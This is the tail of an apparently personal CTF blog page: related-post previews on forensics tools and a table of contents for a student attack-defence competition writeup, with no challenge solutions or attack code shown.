WriteUp赛事信息   项目 内容    赛事 上海公安学院第四届学生实战应用能力大赛网络攻防竞赛（初赛）   时间 2026-11-29 09:00–11:00   形式 线上，...</div></div></div></a><a class="pagination-related" href="/2026/03/15/Capture_The_Flag_%E5%A4%BA%E6%97%97%E8%B5%9B/CTF%E8%A7%A3%E9%A2%98%E5%A6%99%E5%85%B7/MP3Stego/" title="MP3Stego"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-03-15</div><div class="info-item-2">MP3Stego</div></div><div class="info-2"><div class="info-item-1">D: cd D:\CaptureTheFlag\CTFTool\MP3Stego_1_1_19 把需要分析的mp3文件也拖到Decode.exe所在目录 Decode.exe -X 文件名 Decode.exe -X Genshin....</div></div></div></a><a class="pagination-related" href="/2026/03/15/Capture_The_Flag_%E5%A4%BA%E6%97%97%E8%B5%9B/%E5%A4%BA%E6%97%97%E8%B5%9BWrite-up/%E5%AD%A6%E9%95%BF%E7%9A%84%E6%8C%91%E6%88%98%E9%A2%98/%E5%93%88%E5%9F%BA%E7%B1%B3/" title="哈基米"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-03-15</div><div class="info-item-2">哈基米</div></div><div class="info-2"><div class="info-item-1">‌‌‌‌‍‬‍‬fakeflag‌‌‌‌‍‬‌{‌‌‌‌‍‬‌‍ni‌‌‌‌‍‬‍‌‌‌‌‍‬‌‌‌‌‍‬‍‌‌‌‌‌‌‌‌‌‌‌‌‍_‌‌‌‌‍‍‌‌‌‌‍‬‍‌‌‌‌‌‌‌zhi‌‌‌‌‍‍‍‌‌‌‌‍‍‌‌‌‌‍‌‍_‌‌‌‌‌...</div></div></div></a><a class="pagination-related" href="/2026/03/15/Capture_The_Flag_%E5%A4%BA%E6%97%97%E8%B5%9B/CTF%E8%A7%A3%E9%A2%98%E5%A6%99%E5%85%B7/bkcrack/" title="bkcrack"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-03-15</div><div class="info-item-2">bkcrack</div></div><div class="info-2"><div class="info-item-1">D: cd D:\CaptureTheFlag\CTFTool\bkcrack-1.7.1-win64 bkcrack 是一个用于破解使用传统 ZIP 加密（PKZIP Cipher）的 ZIP 文件的工具，基于 Biham 和 Ko...</div></div></div></a><a class="pagination-related" href="/2026/03/15/Capture_The_Flag_%E5%A4%BA%E6%97%97%E8%B5%9B/CTF%E8%A7%A3%E9%A2%98%E5%A6%99%E5%85%B7/linux%E8%99%9A%E6%8B%9F%E6%9C%BA/" title="linux虚拟机"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-03-15</div><div class="info-item-2">linux虚拟机</div></div><div class="info-2"><div class="info-item-1">虚拟机（Virtual Machine）指通过软件模拟的具有完整硬件系统功能的、运行在一个完全隔离环境中的完整计算机系统。在实体计算机中能够完成的工作在虚拟机中都能够实现。在计算机中创建虚拟机时，需要将实体机的部分硬盘和内存容量作为虚...</div></div></div></a><a class="pagination-related" href="/2026/03/15/Capture_The_Flag_%E5%A4%BA%E6%97%97%E8%B5%9B/CTF%E8%A7%A3%E9%A2%98%E5%A6%99%E5%85%B7/Wireshark/" title="Wireshark"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-03-15</div><div class="info-item-2">Wireshark</div></div><div class="info-2"><div class="info-item-1">网络协议分析工具，用于捕获和分析网络流量。网络流量分析是指捕捉网络中流动的数据包，并通过查看包内部数据以及进行相关的协议、流量分析、统计等来发现网络运行过程中出现的问题。 在应急响应与日常运维中都是至关重要的步骤。 对于取证分析，在C...</div></div></div></a></div></div><hr class="custom-hr"/><div id="post-comment"><div class="comment-head"><div class="comment-headline"><i class="fas fa-comments fa-fw"></i><span> 评论</span></div></div><div class="comment-wrap"><div><div id="utterances-wrap"></div></div></div></div></div><div class="aside-content" id="aside-content"><div class="card-widget card-info text-center"><div class="avatar-img"><img src="/img/avatar.jpg" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/ loading='lazy'></div><div class="author-info-name">琉璃幻彩</div><div class="author-info-description">琉璃幻彩的个人博客，记录 CTF 夺旗赛、电子取证、网络安全工具与日常技术研究。</div><div class="site-data"><a href="/archives/"><div class="headline">文章</div><div class="length-num">280</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">228</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">40</div></a></div><a id="card-info-btn" target="_blank" rel="noopener" href="https://github.com/FighterGodNemo"><i class="fab fa-github"></i><span>Follow Me</span></a><div class="card-info-social-icons"><a class="social-icon" href="https://github.com/FighterGodNemo" title="Github" target="_blank"><i class="fab fa-github"></i></a><div class="qr-code-wrapper"><a class="social-icon" href="javascript:void(0)" title="微信"><i class="fab fa-weixin"></i></a><div class="qr-code-popup"><img src="/img/qrcode/wechat-qr.png" alt="微信二维码"/ loading='lazy'></div></div><div class="qr-code-wrapper"><a class="social-icon" href="javascript:void(0)" title="QQ"><i class="fab fa-qq"></i></a><div class="qr-code-popup"><img src="/img/qrcode/qq-qr.png" alt="QQ二维码"/ loading='lazy'></div></div><div class="copy-text-wrapper"><a class="social-icon" href="javascript:void(0)" title="Steam好友代码：1905706957" data-copy-text="1905706957"><i class="fab fa-steam"></i></a><div class="copy-text-popup"><h3>Steam好友代码</h3><p>1905706957</p><p class="copy-hint">点击图标复制</p></div></div><a class="social-icon" href="mailto:guliujia2233@outlook.com" title="Email" target="_blank"><i class="fas fa-envelope"></i></a></div></div><div class="card-widget card-announcement"><div class="item-headline"><i class="fas fa-bullhorn fa-shake"></i><span>公告</span></div><div class="announcement_content">热爱 CTF 和 Forensic 的网安人一枚～
+欢迎各位大佬交流点评！</div></div><div class="sticky_layout"><div class="card-widget" id="card-toc"><div class="item-headline"><i class="fas fa-stream"></i><span>目录</span><span class="toc-percentage"></span></div><div class="toc-content"><ol class="toc"><li class="toc-item toc-level-1"><a class="toc-link" href="#SPC-%E7%AC%AC%E5%9B%9B%E5%B1%8A%E5%AD%A6%E7%94%9F%E5%AE%9E%E6%88%98%E5%BA%94%E7%94%A8%E8%83%BD%E5%8A%9B%E5%A4%A7%E8%B5%9B%E7%BD%91%E7%BB%9C%E6%94%BB%E9%98%B2%E7%AB%9E%E8%B5%9B%E5%86%B3%E8%B5%9B-WriteUp"><span class="toc-number">1.</span> <span class="toc-text">SPC 第四届学生实战应用能力大赛网络攻防竞赛决赛 WriteUp</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E8%B5%9B%E4%BA%8B%E4%BF%A1%E6%81%AF"><span class="toc-number">1.1.</span> <span class="toc-text">赛事信息</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%8C%BA%E5%9D%97%E9%93%BE"><span class="toc-number">1.2.</span> <span class="toc-text">区块链</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E9%87%91%E5%BA%93%E7%9A%84%E6%B7%B1%E5%BA%A6"><span class="toc-number">1.2.1.</span> <span class="toc-text">金库的深度</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#%E9%A2%98%E7%9B%AE%E4%BF%A1%E6%81%AF"><span class="toc-number">1.2.1.1.</span> <span class="toc-text">题目信息</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E5%AD%98%E5%82%A8%E5%B8%83%E5%B1%80"><span class="toc-number">1.2.1.2.</span> <span class="toc-text">存储布局</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E5%8F%8D%E6%B1%87%E7%BC%96-runtime"><span class="toc-number">1.2.1.3.</span> <span class="toc-text">反汇编 runtime</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E8%AE%A1%E7%AE%97%E6%A7%BD%E5%8F%B7"><span class="toc-number">1.2.1.4.</span> <span class="toc-text">计算槽号</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E5%8F%96%E5%87%BA%E5%87%AD%E6%8D%AE"><span class="toc-number">1.2.1.5.</span> <span class="toc-text">取出凭据</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#Flag"><span class="toc-number">1.2.1.6.</span> <span class="toc-text">Flag</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E5%9D%91"><span class="toc-number">1.2.1.7.</span> <span class="toc-text">坑</span></a></li></ol></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%8C%BA%E5%9D%97%E8%BF%9E%E8%BF%9E%E7%9C%8B"><span class="toc-number">1.2.2.</span> <span class="toc-text">区块连连看</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#%E9%A2%98%E7%9B%AE%E4%BF%A1%E6%81%AF-1"><span class="toc-number">1.2.2.1.</span> <span class="toc-text">题目信息</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E6%95%B0%E6%8D%AE%E8%A7%82%E5%AF%9F"><span class="toc-number">1.2.2.2.</span> <span class="toc-text">数据观察</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E4%B8%89%E6%AD%A5%E8%BF%98%E5%8E%9F"><span class="toc-number">1.2.2.3.</span> <span class="toc-text">三步还原</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E5%AE%8C%E6%95%B4%E8%84%9A%E6%9C%AC"><span class="toc-number">1.2.2.4.</span> <span class="toc-text">完整脚本</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#Flag-1"><span class="toc-number">1.2.2.5.</span> <span class="toc-text">Flag</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E5%9D%91-1"><span class="toc-number">1.2.2.6.</span> <span class="toc-text">坑</span></a></li></ol></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#ai"><span class="toc-number">1.3.</span> <span class="toc-text">ai</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E8%A2%AB%E8%B0%83%E5%8C%85%E7%9A%84%E4%BE%9D%E8%B5%96"><span class="toc-number">1.3.1.</span> <span class="toc-text">被调包的依赖</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#%E9%A2%98%E7%9B%AE%E4%BF%A1%E6%81%AF-2"><span class="toc-number">1.3.1.1.</span> <span class="toc-text">题目信息</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E7%AC%AC%E4%B8%80%E6%AD%A5%EF%BC%9A%E5%8F%AA%E8%AF%BB%E6%97%A5%E5%BF%97"><span class="toc-number">1.3.1.2.</span> <span class="toc-text">第一步：只读日志</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E7%AC%AC%E4%BA%8C%E6%AD%A5%EF%BC%9A%E9%9D%99%E6%80%81%E8%AF%BB-wheel"><span class="toc-number">1.3.1.3.</span> <span class="toc-text">第二步：静态读 wheel</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E7%AC%AC%E4%B8%89%E6%AD%A5%EF%BC%9A%E8%BF%98%E5%8E%9F"><span class="toc-number">1.3.1.4.</span> <span class="toc-text">第三步：还原</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E8%87%AA%E6%A3%80"><span class="toc-number">1.3.1.5.</span> <span class="toc-text">自检</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#Flag-2"><span class="toc-number">1.3.1.6.</span> <span class="toc-text">Flag</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E5%9D%91-2"><span class="toc-number">1.3.1.7.</span> <span class="toc-text">坑</span></a></li></ol></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%BC%9A%E6%B3%84%E5%AF%86%E7%9A%84%E7%9B%B8%E4%BC%BC%E5%BA%A6"><span class="toc-number">1.3.2.</span> <span class="toc-text">会泄密的相似度</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#%E9%A2%98%E7%9B%AE%E4%BF%A1%E6%81%AF-3"><span class="toc-number">1.3.2.1.</span> <span class="toc-text">题目信息</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E6%97%A5%E5%BF%97%E7%BB%93%E6%9E%84"><span class="toc-number">1.3.2.2.</span> <span class="toc-text">日志结构</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E5%8E%9F%E7%90%86"><span class="toc-number">1.3.2.3.</span> <span class="toc-text">原理</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E7%BB%93%E6%9E%9C%E4%B8%8E%E7%BD%AE%E4%BF%A1%E5%BA%A6"><span class="toc-number">1.3.2.4.</span> <span class="toc-text">结果与置信度</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#Flag-3"><span class="toc-number">1.3.2.5.</span> <span class="toc-text">Flag</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E5%9D%91-3"><span class="toc-number">1.3.2.6.</span> <span class="toc-text">坑</span></a></li></ol></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#crypto"><span class="toc-number">1.4.</span> <span class="toc-text">crypto</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#theme"><span class="toc-number">1.4.1.</span> <span class="toc-text">theme</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#%E9%A2%98%E7%9B%AE%E4%BF%A1%E6%81%AF-4"><span class="toc-number">1.4.1.1.</span> <span class="toc-text">题目信息</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E7%AC%AC%E4%B8%80%E6%AD%A5%EF%BC%9AJava-%E5%B1%82%E6%8B%BF%E5%88%B0%E7%A1%AC%E7%BC%96%E7%A0%81%E5%AF%86%E6%96%87"><span class="toc-number">1.4.1.2.</span> <span class="toc-text">第一步：Java 层拿到硬编码密文</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E7%AC%AC%E4%BA%8C%E6%AD%A5%EF%BC%9A%E5%8F%8D%E6%B1%87%E7%BC%96-so-%E6%89%BE%E5%8F%98%E6%8D%A2%E9%93%BE"><span class="toc-number">1.4.1.3.</span> <span class="toc-text">第二步：反汇编 so 找变换链</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E7%AC%AC%E4%B8%89%E6%AD%A5%EF%BC%9A%E5%80%92%E5%BA%8F%E8%A7%A3%E5%AF%86"><span class="toc-number">1.4.1.4.</span> <span class="toc-text">第三步：倒序解密</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E9%AA%8C%E8%AF%81"><span class="toc-number">1.4.1.5.</span> <span class="toc-text">验证</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#Flag-4"><span class="toc-number">1.4.1.6.</span> <span class="toc-text">Flag</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E5%9D%91-4"><span class="toc-number">1.4.1.7.</span> <span class="toc-text">坑</span></a></li></ol></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#misc"><span class="toc-number">1.5.</span> <span class="toc-text">misc</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#OhMyGod"><span class="toc-number">1.5.1.</span> <span class="toc-text">OhMyGod</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#%E9%A2%98%E7%9B%AE%E4%BF%A1%E6%81%AF-5"><span class="toc-number">1.5.1.1.</span> <span class="toc-text">题目信息</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E6%B5%81%E9%87%8F%E6%A6%82%E8%A7%88"><span class="toc-number">1.5.1.2.</span> <span class="toc-text">流量概览</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E8%A7%A3%E5%AF%86%E8%A7%84%E5%88%99"><span class="toc-number">1.5.1.3.</span> <span class="toc-text">解密规则</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E5%91%BD%E4%BB%A4%E5%BA%8F%E5%88%97%E8%BF%98%E5%8E%9F"><span class="toc-number">1.5.1.4.</span> <span class="toc-text">命令序列还原</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#Flag-5"><span class="toc-number">1.5.1.5.</span> <span class="toc-text">Flag</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E5%9D%91-5"><span class="toc-number">1.5.1.6.</span> <span class="toc-text">坑</span></a></li></ol></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#reverse"><span class="toc-number">1.6.</span> <span class="toc-text">reverse</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#reverse-%E7%AC%AC1%E9%A2%98-%C2%B7-%E5%BD%B1%E5%AD%90%EF%BC%88shadow-apk%EF%BC%89%E2%80%94%E2%80%94-%E5%8D%81%E4%BA%BF%E6%AC%A1%E7%82%B9%E5%87%BB-v2-%E7%AD%BE%E5%90%8D%E8%AF%81%E4%B9%A6"><span class="toc-number">1.6.1.</span> <span class="toc-text">reverse 第1题 · 影子（shadow.apk）—— 十亿次点击 + v2 签名证书</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#%E4%B8%80%E5%8F%A5%E8%AF%9D%E5%85%AC%E5%BC%8F"><span class="toc-number">1.6.1.1.</span> <span class="toc-text">一句话公式</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#1-%E5%AE%9A%E4%BD%8D%E7%94%9F%E6%88%90%E9%80%BB%E8%BE%91"><span class="toc-number">1.6.1.2.</span> <span class="toc-text">1 定位生成逻辑</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#2-%E8%BF%98%E5%8E%9F-c-J-%E4%B8%8E-native"><span class="toc-number">1.6.1.3.</span> <span class="toc-text">2 还原 c(J) 与 native</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#3-%E6%8F%90%E5%8F%96%E7%AD%BE%E5%90%8D%E8%AF%81%E4%B9%A6%EF%BC%88%E6%9C%AC%E9%A2%98%E6%9C%80%E5%AE%B9%E6%98%93%E8%B5%B0%E9%94%99%E7%9A%84%E4%B8%80%E6%AD%A5%EF%BC%89"><span class="toc-number">1.6.1.4.</span> <span class="toc-text">3 提取签名证书（本题最容易走错的一步）</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#4-%E5%A4%8D%E7%8E%B0%E8%84%9A%E6%9C%AC%EF%BC%88%E5%8F%AA%E4%BE%9D%E8%B5%96%E6%A0%87%E5%87%86%E5%BA%93%EF%BC%89"><span class="toc-number">1.6.1.5.</span> <span class="toc-text">4 复现脚本（只依赖标准库）</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#5-%E8%BE%93%E5%87%BA"><span class="toc-number">1.6.1.6.</span> <span class="toc-text">5 输出</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#6-%E8%B8%A9%E8%BF%87%E7%9A%84%E5%9D%91"><span class="toc-number">1.6.1.7.</span> <span class="toc-text">6 踩过的坑</span></a></li></ol></li><li class="toc-item toc-level-3"><a class="toc-link" href="#reverse-%E7%AC%AC2%E9%A2%98-%C2%B7-43802-mrp-%E2%80%94%E2%80%94-%E8%97%8F%E5%9C%A8-game-ext-%E9%87%8C%E7%9A%84-gzip-Base64"><span class="toc-number">1.6.2.</span> <span class="toc-text">reverse 第2题 · 43802.mrp —— 藏在 game.ext 里的 gzip + Base64</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#%E4%B8%80%E5%8F%A5%E8%AF%9D%E5%85%AC%E5%BC%8F-1"><span class="toc-number">1.6.2.1.</span> <span class="toc-text">一句话公式</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#1-%E5%88%A4%E6%A0%BC%E5%BC%8F%E4%B8%8E%E7%9B%AE%E5%BD%95%E8%A1%A8"><span class="toc-number">1.6.2.2.</span> <span class="toc-text">1 判格式与目录表</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#2-game-ext-%E5%85%B6%E5%AE%9E%E6%98%AF-gzip"><span class="toc-number">1.6.2.3.</span> <span class="toc-text">2 game.ext 其实是 gzip</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#3-%E8%A7%A3%E5%8E%8B%E6%B5%81%E9%87%8C%E7%9A%84-Base64"><span class="toc-number">1.6.2.4.</span> <span class="toc-text">3 解压流里的 Base64</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#4-%E5%A4%8D%E7%8E%B0%E8%84%9A%E6%9C%AC%E4%B8%8E%E8%BE%93%E5%87%BA"><span class="toc-number">1.6.2.5.</span> <span class="toc-text">4 复现脚本与输出</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#5-%E8%B8%A9%E8%BF%87%E7%9A%84%E5%9D%91"><span class="toc-number">1.6.2.6.</span> <span class="toc-text">5 踩过的坑</span></a></li></ol></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%9C%AA%E8%A7%A3%E9%A2%98%E7%9B%AE%E4%B8%8E%E7%BA%BF%E7%B4%A2"><span class="toc-number">1.7.</span> <span class="toc-text">未解题目与线索</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#Web-%C2%B7-w0rdpr3ss%EF%BC%88400PT%EF%BC%89"><span class="toc-number">1.7.1.</span> <span class="toc-text">Web · w0rdpr3ss（400PT）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Web-%C2%B7-%E6%AF%94%E8%B5%9B%E6%8A%A5%E5%90%8D%E5%B9%B3%E5%8F%B0%EF%BC%88400PT%EF%BC%89"><span class="toc-number">1.7.2.</span> <span class="toc-text">Web · 比赛报名平台（400PT）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#misc-%C2%B7-EzAD%EF%BC%88400PT%EF%BC%89"><span class="toc-number">1.7.3.</span> <span class="toc-text">misc · EzAD（400PT）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#misc-%C2%B7-f1ndflag%EF%BC%88200PT%EF%BC%89"><span class="toc-number">1.7.4.</span> <span class="toc-text">misc · f1ndflag（200PT）</span></a></li></ol></li></ol></li></ol></div></div><div class="card-widget card-recent-post"><div class="item-headline"><i class="fas fa-history"></i><span>最新文章</span></div><div class="aside-list"><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/10/11/%E7%A7%91%E6%8A%80%E6%97%A5%E6%8A%A5/%E7%A7%91%E6%8A%80%E6%97%A5%E6%8A%A5_20261011/" title="科技日报 2026-10-11">科技日报 2026-10-11</a><time datetime="2026-12-13T07:42:27.566Z" title="更新于 2026-12-13 07:42:27">2026-12-13</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/10/12/%E7%A7%91%E6%8A%80%E6%97%A5%E6%8A%A5/%E7%A7%91%E6%8A%80%E6%97%A5%E6%8A%A5_20261012/" title="科技日报 2026-10-12">科技日报 2026-10-12</a><time datetime="2026-12-13T07:42:27.566Z" title="更新于 2026-12-13 07:42:27">2026-12-13</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/10/15/%E7%A7%91%E6%8A%80%E6%97%A5%E6%8A%A5/%E7%A7%91%E6%8A%80%E6%97%A5%E6%8A%A5_20261015/" title="科技日报 2026-10-15">科技日报 2026-10-15</a><time datetime="2026-12-13T07:42:27.566Z" title="更新于 2026-12-13 07:42:27">2026-12-13</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/10/13/%E7%A7%91%E6%8A%80%E6%97%A5%E6%8A%A5/%E7%A7%91%E6%8A%80%E6%97%A5%E6%8A%A5_20261013/" title="科技日报 2026-10-13">科技日报 2026-10-13</a><time datetime="2026-12-13T07:42:27.566Z" title="更新于 2026-12-13 07:42:27">2026-12-13</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/10/16/%E7%A7%91%E6%8A%80%E6%97%A5%E6%8A%A5/%E7%A7%91%E6%8A%80%E6%97%A5%E6%8A%A5_20261016/" title="科技日报 2026-10-16">科技日报 2026-10-16</a><time datetime="2026-12-13T07:42:27.566Z" title="更新于 2026-12-13 07:42:27">2026-12-13</time></div></div></div></div></div></div></main><footer id="footer"><div class="footer-other"><div class="footer-copyright"><span class="copyright">&copy;&nbsp;2025 - 2026 By 琉璃幻彩</span><span class="framework-info"><span id="busuanzi_container_site_pv">本站总访问量 <span id="busuanzi_value_site_pv"></span> 次</span><span class="footer-separator">|</span><span id="busuanzi_container_site_uv">本站访客数 <span id="busuanzi_value_site_uv"></span> 人次</span></span></div></div></footer></div><div id="rightside"><div id="rightside-config-hide"><button id="readmode" type="button" title="阅读模式"><i class="fas fa-book-open"></i></button><button id="hide-aside-btn" type="button" title="单栏和双栏切换"><i class="fas fa-arrows-alt-h"></i></button></div><div id="rightside-config-show"><button id="rightside-config" type="button" title="设置"><i class="fas fa-cog fa-spin"></i></button><button class="close" id="mobile-toc-button" type="button" title="目录"><i class="fas fa-list-ul"></i></button><a id="to_comment" href="#post-comment" title="前往评论"><i class="fas fa-comments"></i></a><button id="go-up" type="button" title="回到顶部"><span class="scroll-percent"></span><i class="fas fa-arrow-up"></i></button></div></div><div><script src="/js/utils.js?v=5.5.4"></script><script src="/js/main.js?v=5.5.4"></script><script src="https://cdn.staticfile.org/medium-zoom/1.1.0/medium-zoom.min.js"></script><script src="https://cdn.staticfile.org/instant.page/5.2.0/instantpage.min.js" type="module"></script><div class="js-pjax"><script>(() => {
+  const isShuoshuo = GLOBAL_CONFIG_SITE.pageType === 'shuoshuo'
+  const option = null
+  const getUtterancesTheme = theme => theme === 'dark' ? 'photon-dark' : 'github-light'
+
+  const loadUtterances = (el = document, key) => {
+    if (isShuoshuo) {
+      window.shuoshuoComment.destroyUtterances = () => {
+        if (el.children.length) {
+          el.innerHTML = ''
+          el.classList.add('no-comment')
+        }
+      }
+    }
+
+    const config = {
+      src: 'https://utteranc.es/client.js',
+      repo: 'FighterGodNemo/FighterGodNemo.github.io',
+      theme: getUtterancesTheme(document.documentElement.getAttribute('data-theme')),
+      crossorigin: 'anonymous',
+      async: true,
+      ...option,
+      'issue-term': isShuoshuo ? key : (option && option['issue-term']) || 'pathname'
+    }
+
+    const ele = document.createElement('script')
+    Object.entries(config).forEach(([key, value]) => ele.setAttribute(key, value))
+    el.querySelector('#utterances-wrap').appendChild(ele)
+  }
+
+  const changeUtterancesTheme = theme => {
+    const iframe = document.querySelector('#utterances-wrap iframe')
+    if (iframe) {
+      const message = {
+        type: 'set-theme',
+        theme: getUtterancesTheme(theme)
+      };
+      iframe.contentWindow.postMessage(message, 'https://utteranc.es')
+    }
+  }
+
+  btf.addGlobalFn('themeChange', changeUtterancesTheme, 'utterances')
+
+  if (isShuoshuo) {
+    'Utterances' === 'Utterances'
+      ? window.shuoshuoComment = { loadComment: loadUtterances }
+      : window.loadOtherComment = loadUtterances
+    return
+  }
+  
+  if ('Utterances' === 'Utterances' || !false) {
+    if (false) btf.loadComment(document.getElementById('utterances-wrap'), loadUtterances)
+    else loadUtterances()
+  } else {
+    window.loadOtherComment = loadUtterances
+  }
+})()</script></div><script src="/js/custom.js?v=20260402-2"></script><link rel="stylesheet" href="https://cdn.bootcdn.net/ajax/libs/aplayer/1.10.1/APlayer.min.css" media="print" onload="this.media='all'"><script src="https://cdn.bootcdn.net/ajax/libs/aplayer/1.10.1/APlayer.min.js"></script><script src="https://cdn.staticfile.org/butterfly-extsrc/1.1.6/metingjs/dist/Meting.min.js"></script><script>(() => {
+  const destroyAplayer = () => {
+    if (window.aplayers) {
+      for (let i = 0; i < window.aplayers.length; i++) {
+        if (!window.aplayers[i].options.fixed) {
+          window.aplayers[i].destroy()
+        }
+      }
+    }
+  }
+
+  const runMetingJS = () => {
+    typeof loadMeting === 'function' && document.getElementsByClassName('aplayer').length && loadMeting()
+  }
+
+  btf.addGlobalFn('pjaxSend', destroyAplayer, 'destroyAplayer')
+  btf.addGlobalFn('pjaxComplete', loadMeting, 'runMetingJS')
+})()</script><script src="https://cdn.staticfile.org/pjax/0.2.8/pjax.min.js" defer="defer"></script><script>document.addEventListener('DOMContentLoaded', () => {
+  const pjaxSelectors = ["meta[property=\"og:image\"]","meta[property=\"og:title\"]","meta[property=\"og:url\"]","meta[property=\"og:description\"]","link[rel=\"canonical\"]","head > title","#config-diff","#body-wrap","#rightside-config-hide","#rightside-config-show",".js-pjax"]
+
+  window.pjax = new Pjax({
+    elements: 'a:not([target="_blank"])',
+    selectors: pjaxSelectors,
+    cacheBust: false,
+    analytics: false,
+    scrollRestoration: false
+  })
+
+  const triggerPjaxFn = (val) => {
+    if (!val) return
+    Object.values(val).forEach(fn => {
+      try {
+        fn()
+      } catch (err) {
+        console.debug('Pjax callback failed:', err)
+      }
+    })
+  }
+
+  document.addEventListener('pjax:send', () => {
+    // removeEventListener
+    btf.removeGlobalFnEvent('pjaxSendOnce')
+    btf.removeGlobalFnEvent('themeChange')
+
+    // reset readmode
+    const $bodyClassList = document.body.classList
+    if ($bodyClassList.contains('read-mode')) $bodyClassList.remove('read-mode')
+
+    triggerPjaxFn(window.globalFn.pjaxSend)
+  })
+
+  document.addEventListener('pjax:complete', () => {
+    btf.removeGlobalFnEvent('pjaxCompleteOnce')
+    document.querySelectorAll('script[data-pjax]').forEach(item => {
+      const newScript = document.createElement('script')
+      const content = item.text || item.textContent || item.innerHTML || ""
+      Array.from(item.attributes).forEach(attr => newScript.setAttribute(attr.name, attr.value))
